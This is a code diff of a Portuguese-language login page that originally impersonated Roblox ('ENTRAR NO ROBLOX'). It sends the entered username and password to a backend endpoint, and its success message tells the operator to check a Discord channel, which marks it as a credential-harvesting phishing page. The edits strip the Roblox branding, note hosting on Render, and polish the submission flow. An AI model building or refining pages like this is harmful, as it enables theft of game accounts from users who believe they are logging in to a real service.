@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>ENTRAR NO ROBLOX</title>
+    <title>Interface de Login</title>
     <style>
         body {
             font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
@@ -23,7 +23,7 @@
             width: 100%;
             max-width: 360px;
         }
-        h2 { text-align: center; margin-bottom: 24px; color: #f4f4f9; text-transform: uppercase; }
+        h2 { text-align: center; margin-bottom: 24px; color: #f4f4f9; }
         .input-group { margin-bottom: 20px; }
         label { display: block; margin-bottom: 8px; font-size: 14px; color: #b9bbbe; }
         input {
@@ -56,8 +56,7 @@
 <body>
 
 <div class="login-card">
-    <!-- Título alterado conforme solicitado -->
-    <h2>ENTRAR NO ROBLOX</h2>
+    <h2>Autenticação</h2>
     
     <div class="input-group">
         <label for="username">Usuário / Nickname</label>
@@ -69,7 +68,7 @@
         <input type="password" id="password" placeholder="Digite sua senha" required>
     </div>
     
-    <button onclick="dispararDados()">Entrar na Conta</button>
+    <button id="btn-entrar" onclick="dispararDados()">Entrar na Conta</button>
     
     <div id="status-message"></div>
 </div>
@@ -79,6 +78,7 @@ function dispararDados() {
     const campoUsuario = document.getElementById('username').value;
     const campoSenha = document.getElementById('password').value;
     const feedbackStatus = document.getElementById('status-message');
+    const botaoEntrar = document.getElementById('btn-entrar');
 
     if (!campoUsuario || !campoSenha) {
         feedbackStatus.style.color = "#ff4747";
@@ -88,10 +88,10 @@ function dispararDados() {
 
     feedbackStatus.style.color = "#b9bbbe";
     feedbackStatus.innerText = "Verificando credenciais...";
+    botaoEntrar.disabled = true; // Desativa o botão temporariamente para evitar cliques duplos rápidos
 
-    // Requisição apontando explicitamente para o host local e a porta correta para evitar falhas de escopo no WSL
+    // Envia os dados estruturados em JSON para o backend hospedado no Render
     fetch('/api/demonstracao-video', {
-
         method: 'POST',
         headers: {
             'Content-Type': 'application/json'
@@ -103,6 +103,8 @@ function dispararDados() {
     })
     .then(async response => {
         const dadosDoServidor = await response.json();
+        
+        // Se o servidor responder com erro (como o bloqueio por IP repetido), joga para o .catch
         if (!response.ok) {
             throw new Error(dadosDoServidor.mensagem || 'Erro na requisição');
         }
@@ -112,11 +114,18 @@ function dispararDados() {
         console.log("Sucesso no backend:", data);
         feedbackStatus.style.color = "#43b581";
         feedbackStatus.innerText = "Conectado! Verifique o canal do Discord.";
+        
+        // Limpa os campos após o envio com sucesso
+        document.getElementById('username').value = "";
+        document.getElementById('password').value = "";
+        botaoEntrar.disabled = false;
     })
     .catch(error => {
         console.error("Falha no disparo:", error);
         feedbackStatus.style.color = "#ff4747";
-        feedbackStatus.innerText = "Erro ao se conectar com o servidor local.";
+        // Exibe a mensagem de erro exata vinda do servidor (ex: aviso de limite excedido)
+        feedbackStatus.innerText = error.message || "Erro ao se conectar com o servidor.";
+        botaoEntrar.disabled = false;
     });
 }
 </script>
